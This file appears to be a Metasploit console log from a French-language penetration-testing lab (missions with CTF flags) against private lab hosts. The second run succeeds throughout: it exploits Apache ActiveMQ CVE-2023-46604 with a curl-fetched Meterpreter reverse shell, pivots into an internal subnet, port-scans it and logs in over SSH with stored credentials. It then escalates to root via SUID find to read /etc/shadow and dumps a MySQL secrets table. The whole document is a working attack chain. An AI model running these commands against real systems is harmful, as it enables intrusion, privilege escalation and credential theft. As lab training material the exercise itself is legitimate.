@@ -1,0 +1,326 @@
+[*] Spooling to file /tmp/tp6.log...
+resource (/tmp/master.rc)> setg ConsoleLogging true
+Console logging is now enabled.
+ConsoleLogging => true
+resource (/tmp/master.rc)> echo ========== MISSION 1 : EXPLOIT ACTIVEMQ CVE-2023-46604 ==========
+[*] exec: echo ========== MISSION 1 : EXPLOIT ACTIVEMQ CVE-2023-46604 ==========
+
+resource (/tmp/master.rc)> use exploit/multi/misc/apache_activemq_rce_cve_2023_46604
+[*] No payload configured, defaulting to cmd/windows/http/x64/meterpreter/reverse_tcp
+resource (/tmp/master.rc)> set RHOSTS 172.23.0.10
+RHOSTS => 172.23.0.10
+resource (/tmp/master.rc)> set RPORT 61616
+RPORT => 61616
+resource (/tmp/master.rc)> set target 1
+[*] Switching from cmd/windows/http/x64/meterpreter/reverse_tcp to cmd/linux/http/x64/meterpreter/reverse_tcp
+target => 1
+resource (/tmp/master.rc)> set FETCH_COMMAND CURL
+FETCH_COMMAND => CURL
+resource (/tmp/master.rc)> set FETCH_WRITABLE_DIR /tmp
+FETCH_WRITABLE_DIR => /tmp
+resource (/tmp/master.rc)> set FETCH_SRVHOST 172.23.0.2
+FETCH_SRVHOST => 172.23.0.2
+resource (/tmp/master.rc)> set FETCH_SRVPORT 8080
+FETCH_SRVPORT => 8080
+resource (/tmp/master.rc)> set payload cmd/linux/http/x64/meterpreter/reverse_tcp
+payload => cmd/linux/http/x64/meterpreter/reverse_tcp
+resource (/tmp/master.rc)> set LHOST 172.23.0.2
+LHOST => 172.23.0.2
+resource (/tmp/master.rc)> set LPORT 4444
+LPORT => 4444
+resource (/tmp/master.rc)> exploit -j -z
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+resource (/tmp/master.rc)> sleep 30
+[*] Started reverse TCP handler on 172.23.0.2:4444 
+[*] 172.23.0.10:61616 - Running automatic check ("set AutoCheck false" to disable)
+[+] 172.23.0.10:61616 - The target appears to be vulnerable. Apache ActiveMQ 5.17.3
+[-] 172.23.0.10:61616 - Exploit failed [bad-config]: Rex::BindFailed The address is already in use or unavailable: (0.0.0.0:8080).
+resource (/tmp/master.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/master.rc)> echo ========== QUI SUIS-JE (session meterpreter) ==========
+[*] exec: echo ========== QUI SUIS-JE (session meterpreter) ==========
+
+resource (/tmp/master.rc)> sessions -C getuid -i 1
+[-] Invalid session identifier: 1
+[-] Session manipulation failed: undefined method 'type' for nil ["/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1682:in 'block (2 levels) in Msf::Ui::Console::CommandDispatcher::Core#cmd_sessions'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1679:in 'Array#each'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1679:in 'block in Msf::Ui::Console::CommandDispatcher::Core#cmd_sessions'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1678:in 'Array#each'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1678:in 'Msf::Ui::Console::CommandDispatcher::Core#cmd_sessions'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in 'Rex::Ui::Text::DispatcherShell#run_command'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in 'block in Rex::Ui::Text::DispatcherShell#run_single'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in 'Array#each'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in 'Rex::Ui::Text::DispatcherShell#run_single'", "/usr/src/metasploit-framework/lib/rex/ui/text/resource.rb:69:in 'Rex::Ui::Text::Resource#load_resource'", "/usr/src/metasploit-framework/lib/msf/ui/console/driver.rb:200:in 'block in Msf::Ui::Console::Driver#initialize'", "/usr/src/metasploit-framework/lib/msf/ui/console/driver.rb:199:in 'Array#each'", "/usr/src/metasploit-framework/lib/msf/ui/console/driver.rb:199:in 'Msf::Ui::Console::Driver#initialize'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in 'Class#new'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in 'Metasploit::Framework::Command::Console#driver'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/console.rb:56:in 'Metasploit::Framework::Command::Console#start'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in 'Metasploit::Framework::Command::Base.start'", "./msfconsole:23:in '<main>'"]
+resource (/tmp/master.rc)> sessions -C sysinfo -i 1
+[-] Invalid session identifier: 1
+[-] Session manipulation failed: undefined method 'type' for nil ["/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1682:in 'block (2 levels) in Msf::Ui::Console::CommandDispatcher::Core#cmd_sessions'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1679:in 'Array#each'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1679:in 'block in Msf::Ui::Console::CommandDispatcher::Core#cmd_sessions'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1678:in 'Array#each'", "/usr/src/metasploit-framework/lib/msf/ui/console/command_dispatcher/core.rb:1678:in 'Msf::Ui::Console::CommandDispatcher::Core#cmd_sessions'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:582:in 'Rex::Ui::Text::DispatcherShell#run_command'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:531:in 'block in Rex::Ui::Text::DispatcherShell#run_single'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in 'Array#each'", "/usr/src/metasploit-framework/lib/rex/ui/text/dispatcher_shell.rb:525:in 'Rex::Ui::Text::DispatcherShell#run_single'", "/usr/src/metasploit-framework/lib/rex/ui/text/resource.rb:69:in 'Rex::Ui::Text::Resource#load_resource'", "/usr/src/metasploit-framework/lib/msf/ui/console/driver.rb:200:in 'block in Msf::Ui::Console::Driver#initialize'", "/usr/src/metasploit-framework/lib/msf/ui/console/driver.rb:199:in 'Array#each'", "/usr/src/metasploit-framework/lib/msf/ui/console/driver.rb:199:in 'Msf::Ui::Console::Driver#initialize'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in 'Class#new'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/console.rb:112:in 'Metasploit::Framework::Command::Console#driver'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/console.rb:56:in 'Metasploit::Framework::Command::Console#start'", "/usr/src/metasploit-framework/lib/metasploit/framework/command/base.rb:82:in 'Metasploit::Framework::Command::Base.start'", "./msfconsole:23:in '<main>'"]
+resource (/tmp/master.rc)> echo ========== MISSION 2 : ROUTE PIVOT VERS 172.24.0.0/24 ==========
+[*] exec: echo ========== MISSION 2 : ROUTE PIVOT VERS 172.24.0.0/24 ==========
+
+resource (/tmp/master.rc)> route add 172.24.0.0/24 1
+[-] Not a session: 1
+resource (/tmp/master.rc)> route print
+[*] There are currently no routes defined.
+resource (/tmp/master.rc)> echo ========== MISSION 2 : SCAN INTERNE PAR LA SESSION ==========
+[*] exec: echo ========== MISSION 2 : SCAN INTERNE PAR LA SESSION ==========
+
+resource (/tmp/master.rc)> use auxiliary/scanner/portscan/tcp
+resource (/tmp/master.rc)> set RHOSTS 172.24.0.3 172.24.0.4 172.24.0.5 172.24.0.6
+RHOSTS => 172.24.0.3 172.24.0.4 172.24.0.5 172.24.0.6
+resource (/tmp/master.rc)> set PORTS 22,80,3306,8080
+PORTS => 22,80,3306,8080
+resource (/tmp/master.rc)> set THREADS 8
+THREADS => 8
+resource (/tmp/master.rc)> run
+[*] Scanned 1 of 4 hosts (25% complete)
+[*] Scanned 2 of 4 hosts (50% complete)
+[*] Scanned 3 of 4 hosts (75% complete)
+[*] Scanned 4 of 4 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/master.rc)> echo ========== MISSION 3 : SSH LOGIN jump@172.24.0.3 ==========
+[*] exec: echo ========== MISSION 3 : SSH LOGIN jump@172.24.0.3 ==========
+
+resource (/tmp/master.rc)> use auxiliary/scanner/ssh/ssh_login
+resource (/tmp/master.rc)> set RHOSTS 172.24.0.3
+RHOSTS => 172.24.0.3
+resource (/tmp/master.rc)> set USERNAME jump
+USERNAME => jump
+resource (/tmp/master.rc)> set PASSWORD jump3r!
+PASSWORD => jump3r!
+resource (/tmp/master.rc)> set STOP_ON_SUCCESS true
+STOP_ON_SUCCESS => true
+resource (/tmp/master.rc)> run
+[*] 172.24.0.3:22         - Starting bruteforce
+[*] 172.24.0.3:22 SSH - Testing User/Pass combinations
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/master.rc)> sleep 5
+resource (/tmp/master.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/master.rc)> echo ========== MISSION 3 : QUI, MACHINE, SUID ==========
+[*] exec: echo ========== MISSION 3 : QUI, MACHINE, SUID ==========
+
+resource (/tmp/master.rc)> sessions -c "id; hostname; echo ---SUID---; find / -perm -4000 -type f 2>/dev/null" -i 2
+[-] Invalid session identifier: 2
+resource (/tmp/master.rc)> echo ========== MISSION 4 : ESCALADE find SUID -> root + /etc/shadow ==========
+[*] exec: echo ========== MISSION 4 : ESCALADE find SUID -> root + /etc/shadow ==========
+
+resource (/tmp/master.rc)> sessions -c "find /etc/hostname -exec /bin/sh -p -c 'id; echo ---SHADOW---; head -n 3 /etc/shadow' ';'" -i 2
+[-] Invalid session identifier: 2
+resource (/tmp/master.rc)> echo ========== MISSION 5 : FLAG SERVICE 172.24.0.6:8080 DEPUIS L'INTERNE ==========
+[-] Parse error: Unmatched quote at 65: ...'
+resource (/tmp/master.rc)> sessions -c "exec 3<>/dev/tcp/172.24.0.6/8080; cat <&3" -i 2
+[-] Invalid session identifier: 2
+resource (/tmp/master.rc)> echo ========== MISSION 4b : MYSQL corpdb.secrets PAR LE PIVOT ==========
+[*] exec: echo ========== MISSION 4b : MYSQL corpdb.secrets PAR LE PIVOT ==========
+
+resource (/tmp/master.rc)> use auxiliary/admin/mysql/mysql_sql
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+resource (/tmp/master.rc)> set RHOSTS 172.24.0.5
+RHOSTS => 172.24.0.5
+resource (/tmp/master.rc)> set USERNAME root
+USERNAME => root
+resource (/tmp/master.rc)> set PASSWORD int3rnal
+PASSWORD => int3rnal
+resource (/tmp/master.rc)> set SQL select * from corpdb.secrets
+SQL => select * from corpdb.secrets
+resource (/tmp/master.rc)> run
+[*] Running module against 172.24.0.5
+[-] 172.24.0.5:3306 - Timeout: The connection with (172.24.0.5:3306) timed out.
+[*] Auxiliary module execution completed
+resource (/tmp/master.rc)> echo ========== FIN ==========
+[*] exec: echo ========== FIN ==========
+
+resource (/tmp/master.rc)> spool off
+[*] Spooling to file /tmp/tp6.log...
+resource (/tmp/master.rc)> echo ===== MISSION_1_EXPLOIT_ACTIVEMQ_CVE_2023_46604 =====
+[*] exec: echo ===== MISSION_1_EXPLOIT_ACTIVEMQ_CVE_2023_46604 =====
+
+resource (/tmp/master.rc)> use exploit/multi/misc/apache_activemq_rce_cve_2023_46604
+[*] No payload configured, defaulting to cmd/windows/http/x64/meterpreter/reverse_tcp
+resource (/tmp/master.rc)> set RHOSTS 172.23.0.10
+RHOSTS => 172.23.0.10
+resource (/tmp/master.rc)> set RPORT 61616
+RPORT => 61616
+resource (/tmp/master.rc)> set target 1
+[*] Switching from cmd/windows/http/x64/meterpreter/reverse_tcp to cmd/linux/http/x64/meterpreter/reverse_tcp
+target => 1
+resource (/tmp/master.rc)> set SRVHOST 172.23.0.2
+SRVHOST => 172.23.0.2
+resource (/tmp/master.rc)> set SRVPORT 8080
+SRVPORT => 8080
+resource (/tmp/master.rc)> set FETCH_COMMAND CURL
+FETCH_COMMAND => CURL
+resource (/tmp/master.rc)> set FETCH_WRITABLE_DIR /tmp
+FETCH_WRITABLE_DIR => /tmp
+resource (/tmp/master.rc)> set FETCH_SRVHOST 172.23.0.2
+FETCH_SRVHOST => 172.23.0.2
+resource (/tmp/master.rc)> set FETCH_SRVPORT 8888
+FETCH_SRVPORT => 8888
+resource (/tmp/master.rc)> set payload cmd/linux/http/x64/meterpreter/reverse_tcp
+payload => cmd/linux/http/x64/meterpreter/reverse_tcp
+resource (/tmp/master.rc)> set LHOST 172.23.0.2
+LHOST => 172.23.0.2
+resource (/tmp/master.rc)> set LPORT 4444
+LPORT => 4444
+resource (/tmp/master.rc)> exploit -j -z
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+resource (/tmp/master.rc)> sleep 35
+[*] Started reverse TCP handler on 172.23.0.2:4444 
+[*] 172.23.0.10:61616 - Running automatic check ("set AutoCheck false" to disable)
+[+] 172.23.0.10:61616 - The target appears to be vulnerable. Apache ActiveMQ 5.17.3
+[*] 172.23.0.10:61616 - Using URL: http://172.23.0.2:8080/6tDV1uW4u69B3
+[*] 172.23.0.10:61616 - Sent ClassPathXmlApplicationContext configuration file.
+[*] 172.23.0.10:61616 - Sent ClassPathXmlApplicationContext configuration file.
+[*] Sending stage (3106788 bytes) to 172.23.0.10
+[*] Meterpreter session 1 opened (172.23.0.2:4444 -> 172.23.0.10:41660) at 2026-12-11 16:31:26 +0000
+[*] 172.23.0.10:61616 - Server stopped.
+resource (/tmp/master.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                  Connection
+  --  ----  ----                   -----------                  ----------
+  1         meterpreter x64/linux  root @ activemq.localdomain  172.23.0.2:4444 -> 172.23.0.10:41660 (172.23.0.10)
+
+resource (/tmp/master.rc)> echo ===== QUI_SUIS_JE_meterpreter =====
+[*] exec: echo ===== QUI_SUIS_JE_meterpreter =====
+
+resource (/tmp/master.rc)> sessions -C getuid -i 1
+[*] Running 'getuid' on meterpreter session 1 (172.23.0.10)
+Server username: root
+resource (/tmp/master.rc)> sessions -C sysinfo -i 1
+[*] Running 'sysinfo' on meterpreter session 1 (172.23.0.10)
+Computer     : activemq.localdomain
+OS           : Debian 11.4 (Linux 6.18.58.1-microsoft-standard-WSL2)
+Architecture : x64
+BuildTuple   : x86_64-linux-musl
+Meterpreter  : x64/linux
+resource (/tmp/master.rc)> echo ===== MISSION_2_ROUTE_PIVOT_172.24.0.0 =====
+[*] exec: echo ===== MISSION_2_ROUTE_PIVOT_172.24.0.0 =====
+
+resource (/tmp/master.rc)> route add 172.24.0.0/24 1
+[*] Route added
+resource (/tmp/master.rc)> route print
+
+IPv4 Active Routing Table
+=========================
+
+   Subnet             Netmask            Gateway
+   ------             -------            -------
+   172.24.0.0         255.255.255.0      Session 1
+
+[*] There are currently no IPv6 routes defined.
+resource (/tmp/master.rc)> echo ===== MISSION_2_SCAN_INTERNE =====
+[*] exec: echo ===== MISSION_2_SCAN_INTERNE =====
+
+resource (/tmp/master.rc)> use auxiliary/scanner/portscan/tcp
+resource (/tmp/master.rc)> set RHOSTS 172.24.0.3 172.24.0.4 172.24.0.5 172.24.0.6
+RHOSTS => 172.24.0.3 172.24.0.4 172.24.0.5 172.24.0.6
+resource (/tmp/master.rc)> set PORTS 22,80,3306,8080
+PORTS => 22,80,3306,8080
+resource (/tmp/master.rc)> set THREADS 8
+THREADS => 8
+resource (/tmp/master.rc)> run
+[+] 172.24.0.3            - 172.24.0.3:22 - TCP OPEN
+[*] Scanned 1 of 4 hosts (25% complete)
+[+] 172.24.0.4            - 172.24.0.4:80 - TCP OPEN
+[*] Scanned 2 of 4 hosts (50% complete)
+[+] 172.24.0.5            - 172.24.0.5:3306 - TCP OPEN
+[*] Scanned 3 of 4 hosts (75% complete)
+[+] 172.24.0.6            - 172.24.0.6:8080 - TCP OPEN
+[*] Scanned 4 of 4 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/master.rc)> echo ===== MISSION_3_SSH_LOGIN_jump =====
+[*] exec: echo ===== MISSION_3_SSH_LOGIN_jump =====
+
+resource (/tmp/master.rc)> use auxiliary/scanner/ssh/ssh_login
+resource (/tmp/master.rc)> set RHOSTS 172.24.0.3
+RHOSTS => 172.24.0.3
+resource (/tmp/master.rc)> set USERNAME jump
+USERNAME => jump
+resource (/tmp/master.rc)> set PASSWORD jump3r!
+PASSWORD => jump3r!
+resource (/tmp/master.rc)> set STOP_ON_SUCCESS true
+STOP_ON_SUCCESS => true
+resource (/tmp/master.rc)> run
+[*] 172.24.0.3:22         - Starting bruteforce
+[*] 172.24.0.3:22 SSH - Testing User/Pass combinations
+[+] 172.24.0.3:22         - Success: 'jump:jump3r!' 'uid=1000(jump) gid=1000(jump) groups=1000(jump) Linux internal 6.18.58.1-microsoft-standard-WSL2 #1 SMP PREEMPT_DYNAMIC Tue Oct 27 00:24:11 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux '
+[*] SSH session 2 opened (172.23.0.2-172.23.0.10:58926 -> Remote Pipe) at 2026-12-11 16:32:04 +0000
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/master.rc)> sleep 5
+resource (/tmp/master.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                  Connection
+  --  ----  ----                   -----------                  ----------
+  1         meterpreter x64/linux  root @ activemq.localdomain  172.23.0.2:4444 -> 172.23.0.10:41660 (172.23.0.10)
+  2         shell linux            SSH jump @ Remote Pipe       172.23.0.2-172.23.0.10:58926 -> Remote Pipe (172.24.0.3)
+
+resource (/tmp/master.rc)> echo ===== MISSION_3_QUI_MACHINE_SUID =====
+[*] exec: echo ===== MISSION_3_QUI_MACHINE_SUID =====
+
+resource (/tmp/master.rc)> sessions -c "id; hostname; echo ---SUID---; find / -perm -4000 -type f 2>/dev/null" -i 2
+[*] Running 'id; hostname; echo ---SUID---; find / -perm -4000 -type f 2>/dev/null' on shell session 2 (172.24.0.3)
+uid=1000(jump) gid=1000(jump) groups=1000(jump)
+internal
+---SUID---
+/usr/bin/gpasswd
+/usr/bin/su
+/usr/bin/mount
+/usr/bin/umount
+/usr/bin/find
+/usr/bin/newgrp
+/usr/bin/chsh
+/usr/bin/passwd
+/usr/bin/chfn
+/usr/lib/openssh/ssh-keysign
+
+resource (/tmp/master.rc)> echo ===== MISSION_4_ESCALADE_find_SUID_root_shadow =====
+[*] exec: echo ===== MISSION_4_ESCALADE_find_SUID_root_shadow =====
+
+resource (/tmp/master.rc)> sessions -c "find /etc/hostname -exec /bin/sh -p -c 'id; echo ---SHADOW---; head -n 3 /etc/shadow' ';'" -i 2
+[*] Running 'find /etc/hostname -exec /bin/sh -p -c 'id; echo ---SHADOW---; head -n 3 /etc/shadow' ';'' on shell session 2 (172.24.0.3)
+uid=1000(jump) gid=1000(jump) euid=0(root) groups=1000(jump)
+---SHADOW---
+root:*:20771:0:99999:7:::
+daemon:*:20771:0:99999:7:::
+bin:*:20771:0:99999:7:::
+
+resource (/tmp/master.rc)> echo ===== MISSION_5_FLAG_SERVICE_172.24.0.6_8080 =====
+[*] exec: echo ===== MISSION_5_FLAG_SERVICE_172.24.0.6_8080 =====
+
+resource (/tmp/master.rc)> sessions -c "exec 3<>/dev/tcp/172.24.0.6/8080; cat <&3" -i 2
+[*] Running 'exec 3<>/dev/tcp/172.24.0.6/8080; cat <&3' on shell session 2 (172.24.0.3)
+HTTP/1.0 200 OKrnrnFLAG{lateral_movement_success}n
+resource (/tmp/master.rc)> echo ===== MISSION_4b_MYSQL_corpdb_secrets =====
+[*] exec: echo ===== MISSION_4b_MYSQL_corpdb_secrets =====
+
+resource (/tmp/master.rc)> use auxiliary/admin/mysql/mysql_sql
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+resource (/tmp/master.rc)> set RHOSTS 172.24.0.5
+RHOSTS => 172.24.0.5
+resource (/tmp/master.rc)> set USERNAME root
+USERNAME => root
+resource (/tmp/master.rc)> set PASSWORD int3rnal
+PASSWORD => int3rnal
+resource (/tmp/master.rc)> set SQL select * from corpdb.secrets
+SQL => select * from corpdb.secrets
+resource (/tmp/master.rc)> run
+[*] Running module against 172.24.0.5
+[*] 172.24.0.5:3306 - Sending statement: 'select * from corpdb.secrets'...
+[*] 172.24.0.5:3306 -  | FLAG{deep_dive_db_access} |
+[*] Auxiliary module execution completed
+resource (/tmp/master.rc)> echo ===== FIN =====
+[*] exec: echo ===== FIN =====
+
+resource (/tmp/master.rc)> spool off
